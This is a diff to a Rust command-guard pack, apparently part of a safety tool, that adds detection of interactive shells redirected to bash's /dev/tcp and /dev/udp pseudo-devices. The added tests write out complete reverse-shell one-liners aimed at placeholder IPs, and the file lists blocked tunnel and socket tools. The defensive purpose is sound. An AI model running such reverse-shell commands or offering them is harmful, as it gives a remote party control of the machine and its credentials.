@@ -17,7 +17,9 @@
 //!     `ssh -L` (a *local* forward, which pulls a remote port to you) is
 //!     deliberately not matched — it exposes nothing.
 //!   - **Raw sockets**: `ncat`/`netcat`/`socat`, and their PowerShell equivalents
-//!     `Net.Sockets.TcpClient` / `UdpClient` / `ClientWebSocket`.
+//!     `Net.Sockets.TcpClient` / `UdpClient` / `ClientWebSocket`. An interactive
+//!     shell redirected to bash's `/dev/tcp/` or `/dev/udp/` is covered too; a
+//!     plain `echo > /dev/tcp/host/port` port probe is not.
 //!   - **Native pivots**: `netsh interface portproxy`, which needs no
 //!     third-party binary at all.
 //!   - **DNS channels**: the purpose-built tunnels (`dnscat2`, `iodine`), the
@@ -121,6 +123,8 @@ pub const KEYWORDS: &[&str] = &[
     "udpclient",
     "ClientWebSocket",
     "clientwebsocket",
+    "/dev/tcp/",
+    "/dev/udp/",
     "portproxy",
     "PORTPROXY",
     "ssh",
@@ -162,9 +166,9 @@ pub fn create_pack() -> Pack {
         description: "Blocks channels that expose the workstation or bypass network inspection: \
                       ngrok, cloudflared, devtunnel/`code tunnel`, localtunnel, `tailscale funnel`, \
                       `ssh -R`/`-D` reverse and SOCKS forwards, chisel/frp/gost/zrok/bore, \
-                      ncat/netcat/socat, PowerShell raw sockets, `netsh interface portproxy`, DNS \
-                      tunnels (dnscat2/iodine), out-of-band callback domains, and DNS labels long \
-                      enough to be carrying encoded data.",
+                      ncat/netcat/socat, an interactive shell on `/dev/tcp`, PowerShell raw sockets, \
+                      `netsh interface portproxy`, DNS tunnels (dnscat2/iodine), out-of-band \
+                      callback domains, and DNS labels long enough to be carrying encoded data.",
         keywords: KEYWORDS,
         safe_patterns: create_safe_patterns(),
         destructive_patterns: create_destructive_patterns(),
@@ -357,6 +361,25 @@ fn create_destructive_patterns() -> Vec<DestructivePattern> {
             SOCKET_SUGGESTIONS
         ),
         destructive_pattern!(
+            "shell-dev-tcp-socket",
+            // The shell must be interactive (`-i`, alone or bundled with flags
+            // other than `-c`) and must be redirected to the socket itself.
+            // The gap between the two crosses `>&`, `<&` and `&>`, but no
+            // separator and no quoted string, so a one-shot
+            // `bash -c '</dev/tcp/host/22'` stays the port probe it is.
+            r"(?i)\b(?:ba|da|z|k|a)?sh(?:\.exe)?(?:\s+--?[a-z-]+)*?\s+-[abd-z]*i[abd-z]*\b(?:[^|;&\r\n'\x22]|[<>]&|&>)*?(?:&>|[<>]&?)\s*[\x22']?/dev/(?:tcp|udp)/",
+            "An interactive shell redirected to /dev/tcp or /dev/udp hands this machine to a remote host.",
+            High,
+            "`bash -i >& /dev/tcp/host/4444 0>&1` is a complete reverse shell with no extra binary: \
+             bash opens the socket itself, and whoever listens at the other end types commands \
+             with this session's files and credentials. Using the same pseudo-device without an \
+             interactive shell, as a port probe does, is not matched.\n\n\
+             Safer alternatives:\n\
+             - `nc -z host 22` to check that a port answers\n\
+             - Plain `ssh user@host \"command\"` for remote administration",
+            SOCKET_SUGGESTIONS
+        ),
+        destructive_pattern!(
             "powershell-raw-socket",
             r"(?i)\bnet\.sockets\.(?:tcpclient|udpclient|socket|tcplistener)\b|\bnew-object\s+[^|&;\r\n]*\b(?:tcpclient|udpclient|clientwebsocket)\b|\bnet\.websockets\.clientwebsocket\b",
             "PowerShell raw sockets send arbitrary bytes outside any inspectable protocol.",
@@ -511,6 +534,28 @@ mod tests {
                 "$t = New-Object Net.Sockets.TcpClient('drop.example.com',4444)",
                 "powershell-raw-socket",
             ),
+            // The report's command (#754), then the same shell with the flag
+            // bundled, another shell, UDP, and one redirect per stream.
+            (
+                "bash -i >& /dev/tcp/203.0.113.7/4242 0>&1",
+                "shell-dev-tcp-socket",
+            ),
+            (
+                "bash -li &> /dev/tcp/203.0.113.7/4242 <&1",
+                "shell-dev-tcp-socket",
+            ),
+            (
+                "/bin/sh -i >& /dev/udp/203.0.113.7/4242 0>&1",
+                "shell-dev-tcp-socket",
+            ),
+            (
+                "zsh -i 2>&1 > \"/dev/tcp/203.0.113.7/4242\" 0<&1",
+                "shell-dev-tcp-socket",
+            ),
+            (
+                "bash --norc -i < /dev/tcp/203.0.113.7/4242",
+                "shell-dev-tcp-socket",
+            ),
             ("dnscat2 --dns server=drop.example.com", "dns-tunnel-tool"),
             ("iodine -f 203.0.113.5 t.example.com", "dns-tunnel-tool"),
             ("chashell -d exfil.example.com", "dns-tunnel-tool"),
@@ -557,6 +602,16 @@ mod tests {
             // Zero-I/O port probes send nothing.
             "nc -z drop.example.com 443",
             "ncat -z -v example.com 22",
+            // The same with bash's pseudo-device: no interactive shell on the
+            // socket (#754).
+            "echo > /dev/tcp/db.corp.internal/5432",
+            "timeout 1 bash -c '</dev/tcp/db.corp.internal/5432'",
+            "bash -c 'exec 3<>/dev/tcp/db.corp.internal/5432 && echo open'",
+            // An interactive shell that writes to an ordinary file, and one
+            // that ends before the probe starts.
+            "bash -i > /tmp/session.log 2>&1",
+            "bash -i setup.sh; echo > /dev/tcp/db.corp.internal/5432",
+            "rg '/dev/tcp/' scripts/",
             // Lowercase -d is not OpenSSH's SOCKS-forward flag.
             "ssh -d 1080 user@relay.example.com",
             // A client for reaching an already-protected app, not a tunnel.
@@ -636,6 +691,8 @@ mod tests {
             // The broad "nc" keyword makes this pack a candidate for any command
             // containing that substring; prove the resulting regex work is bounded.
             "git config --global user.name 'since concat announce instance advanced'",
+            // Many flags and redirects, and no socket at the end.
+            "bash --aaaa --bbbb --cccc -i >& >& >& <& <& &> &> >& >& aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa /dev/tcp",
         ] {
             assert_matches_within_budget(&pack, command);
         }
